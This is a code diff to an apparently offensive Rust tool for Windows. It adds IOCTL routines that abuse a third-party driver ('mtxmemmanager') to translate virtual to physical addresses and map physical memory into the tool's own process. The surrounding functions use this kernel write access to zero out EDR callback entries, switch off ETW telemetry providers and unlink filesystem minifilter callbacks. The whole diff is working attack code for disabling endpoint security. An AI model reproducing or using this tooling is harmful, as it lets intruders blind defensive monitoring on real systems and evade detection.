@@ -1,12 +1,12 @@
 use std::ffi::CString;
-use std::process;
 use std::ptr::null_mut;
 use std::ptr;
 
+use winapi::ctypes::c_void;
 use winapi::shared::ntdef::HANDLE;
 use winapi::um::errhandlingapi::GetLastError;
 use winapi::um::fileapi::{CreateFileA, OPEN_EXISTING};
-use winapi::um::handleapi::INVALID_HANDLE_VALUE;
+use winapi::um::handleapi::{CloseHandle, INVALID_HANDLE_VALUE};
 use winapi::um::winnt::{
     FILE_ATTRIBUTE_NORMAL, FILE_SHARE_READ, FILE_SHARE_WRITE, GENERIC_READ, GENERIC_WRITE,
 };
@@ -23,11 +23,60 @@ pub struct DbLnkLst {
     pub prev_node: u64
 }
 
+#[repr(C)]
+#[derive(Debug, Default)]
+pub struct BuffGetPhysicalIn {
+    pub addr: u64, 
+    pub q2: u64,
+    pub q3: u64, 
+    pub q4: u64, 
+}
+
+#[repr(C)]
+#[derive(Debug, Default)]
+pub struct BuffGetPhysicalOut {
+    pub va: u64,
+    pub phys_addr: u64, 
+    pub q2: u64
+}
+
+#[repr(C)]
+#[derive(Debug, Default)]
+pub struct BuffSendCreateIn {
+    pub sec_offset: u64,
+    pub map_size: u64, 
+    pub eproc_addr_self: u64,
+    pub q4: u64,
+    pub q5: u64,
+    pub q6: u64,
+    pub q7: u64,
+    pub q8: u64,
+    pub q9: u64,
+    pub win32_protect_value: u64,
+}
+
+#[repr(C)]
+#[derive(Debug, Default)]
+pub struct BuffSendCreateOut {
+    pub q1: u64,
+    pub q2: u64, 
+    pub q3: u64,
+    pub q4: u64,
+    pub q5: u64,
+    pub base_va_of_mapped_pg: u64,
+    pub q7: u64,
+    pub q8: u64,
+    pub q9: u64,
+    pub q10: u64,
+    pub q11: u64,
+    pub q12: u64,
+}
+
 
 /// Opens a handle to the device and returns it
 pub fn get_driver_handle() -> Result<HANDLE, u32> {
     let cstr_device_name =
-        CString::new("\\\\.\\GLOBALROOT\\Device\\OBJINFO").expect("CString conversion failed");
+        CString::new("\\\\.\\GLOBALROOT\\Device\\mtxmemmanager").expect("CString conversion failed");
 
     unsafe {
         let h_device = CreateFileA(
@@ -51,44 +100,143 @@ pub fn get_driver_handle() -> Result<HANDLE, u32> {
 }
 
 
-/// Sends an IOCTL to the driver
-pub unsafe fn send_ioctl_to_driver(
-    h_device: HANDLE,
-    location_to_write_to: u64,
-    size: u32,
-) -> i32 {
+/// Sends an IOCTL to the driver to get the physical address of a VA
+pub unsafe fn ioctl_get_pa_from_va(
+    va_to_query: u64
+) -> Result<u64, i32> {  // Changed return type to return the physical address or error
     // Check if the handle is valid
-    if h_device == INVALID_HANDLE_VALUE {
-        let err = unsafe { GetLastError() };
-        eprintln!("[!] Error: invalid driver handle. GetLastError = {}", err);
-        process::exit(-1);
+    let h_device;
+    match get_driver_handle() {
+        Ok(handle) => {
+            h_device = handle;
+        }
+        Err(err) => {
+            eprintln!("[-] Could not get handle, error: {}. Did not start service...exiting.", err);
+            std::process::exit(-1);
+        }
     }
 
-    // Input buffer is just the address you want to write to
-    let input: u64 = location_to_write_to;
-    let mut bytes_returned: u32 = 0;
+    // Input buffer with proper initialization to match C code
+    let mut input = BuffGetPhysicalIn {
+        addr: va_to_query,
+        q2: 0x4242424242424242,  // Match the C code values
+        q3: 0x4343434343434343,
+        q4: 0x4444444444444444,
+    };
+    let mut output = BuffGetPhysicalOut::default();
+    
+    let mut bytes_returned: u32 = 0;  // Add bytes returned parameter
 
     let success = unsafe {
         DeviceIoControl(
             h_device,
-            0xCF532017, // IOCTL code
-            &input as *const _ as *mut _, // input buffer
-            size,                          // input buffer size
-            location_to_write_to as *mut _,// output buffer = target memory
-            size,                          // output buffer size
-            &mut bytes_returned,
+            0x222018,                                    // IOCTL physical mapping code
+            &mut input as *mut _ as *mut c_void,        // Fixed pointer casting
+            std::mem::size_of::<BuffGetPhysicalIn>() as u32,    // Use actual struct size
+            &mut output as *mut _ as *mut c_void,       // Fixed pointer casting  
+            std::mem::size_of::<BuffGetPhysicalOut>() as u32,   // Use actual struct size
+            &mut bytes_returned,                        // Pass bytes returned
             ptr::null_mut(),
         )
     };
 
-    if success != 0 {
-        let err = unsafe { GetLastError() };
-        eprintln!("[-] DeviceIoControl failed. GetLastError = {}", err);
-        return -1;
+    // Close dat handle
+    unsafe {
+        if !h_device.is_null() {
+            CloseHandle(h_device);
+        }
     }
 
-    success
+    // Fixed the success check logic - DeviceIoControl returns non-zero on SUCCESS
+    if success == 0 {
+        let err = unsafe { GetLastError() };
+        eprintln!("[-] DeviceIoControl failed. GetLastError = {}", err);
+        return Err(err as i32);
+    } else {
+        return Ok(output.phys_addr);  // Return the physical address
+    }
 }
+
+
+/// Sends an IOCTL to the driver to map a physical page
+pub unsafe fn ioctl_map_physical_memory_pg(
+    physical_addr_to_map: u64,
+) -> Result<u64, i32> {  
+
+    // Get handle first
+    let h_device;
+    match get_driver_handle() {
+        Ok(handle) => {
+            h_device = handle;
+        }
+        Err(err) => {
+            eprintln!("[-] Could not get handle, error: {}. Did not start service...exiting.", err);
+            std::process::exit(-1);
+        }
+    }
+
+    // Now we need current EPROCESS
+    let self_eproc;
+    if let Some(eprocess_ptr) = crate::km::get_process_info() {
+        self_eproc = eprocess_ptr as u64;
+        //println!("[+] Current EPROCESS: 0x{:016X}", eprocess_ptr as usize);
+    } else {
+        println!("[-] Failed to get EPROCESS address. Exiting as this is a prerequisite...");
+        std::process::exit(-1);
+    }
+
+
+
+    // Input buffer with proper initialization to match C code
+    let mut input = BuffSendCreateIn {
+        sec_offset: physical_addr_to_map,
+        map_size: 0x1000,
+        eproc_addr_self: self_eproc,
+        q4: 0x44444444,
+        q5: 0x55555555,
+        q6: 0x66666666,
+        q7: 0x00000001,     // must be this to sink appropriately
+        q8: 0x88888888,
+        q9: 0x99999999,
+        win32_protect_value: 0xaaaaa
+    };
+    let mut output = BuffSendCreateOut::default();   // initialize to 0s
+    
+    let mut bytes_returned: u32 = 0;  // Add bytes returned parameter
+
+    let success = unsafe {
+        DeviceIoControl(
+            h_device,
+            0x222004,                                           // IOCTL physical mapping code
+            &mut input as *mut _ as *mut c_void,                // Fixed pointer casting
+            0x100,    // Use actual struct size
+            &mut output as *mut _ as *mut c_void,               // Fixed pointer casting  
+            0x100,   // Use actual struct size
+            &mut bytes_returned,                                // Pass bytes returned
+            ptr::null_mut(),
+        )
+    };
+
+    // Close handle
+    unsafe {
+        if !h_device.is_null() {
+            CloseHandle(h_device);
+        }
+    }
+
+    // Fixed the success check logic - DeviceIoControl returns non-zero on SUCCESS
+    let va;
+    if success == 0 {
+        let err = unsafe { GetLastError() };
+        eprintln!("[-] DeviceIoControl failed. GetLastError = {}", err);
+        return Err(err as i32);
+    } else {
+        va = output.base_va_of_mapped_pg;
+        //println!("[+] Mapped physical page 0x{:x} at VA: 0x{:x}", physical_addr_to_map, va);
+        return Ok(va);  // Return the physical address
+    }
+}
+
 
 
 /// Read & disable EDR callbacks
@@ -121,7 +269,7 @@ pub fn nerf_cb(base_address: u64, cb_type: &str) -> windows::core::Result<Vec<u6
             );
             if km::is_driver_name_matching_edr(&drv_name) {
                 println!("[|]                             `-> matches EDR: {}. Removing...", drv_name);
-                write_qword(addr, 0x00);
+                write_qword(addr, 0x00)?;
             }
         }
     }
@@ -142,7 +290,7 @@ pub fn nerf_etw_prov(
 
     if enable_info == 0x1 {
         println!("[*] Current {} provider enabled status: 0x{:x}. Disabling!", prov_name, enable_info);
-        mem::write_dword(guid_entry + prov_offset, 0x0);
+        mem::write_dword(guid_entry + prov_offset, 0x0)?;
         enable_info = mem::read_dword(guid_entry + prov_offset)?;
     } else if enable_info > 0x1 {
         println!("[-] Error: {} provider is neither 0 or 1 (status: 0x{:x})", prov_name, enable_info);
@@ -234,8 +382,8 @@ pub fn nerf_fs_miniflts(fm_base: u64, offsets: pdb::FmOffsets) -> windows::core:
                             // Now, unlink the list:
                             let next_node_blink = next_node + 0x8;
                             let prev_node_flink = prev_node + 0x0;
-                            mem::write_qword(next_node_blink, prev_node);
-                            mem::write_qword(prev_node_flink, next_node);
+                            mem::write_qword(next_node_blink, prev_node)?;
+                            mem::write_qword(prev_node_flink, next_node)?;
 
                             /* DEBUG: print the node doubly linked list (again)
                             let prev_node2 = mem::read_qword(cb_node_ptr + 0x8)?;
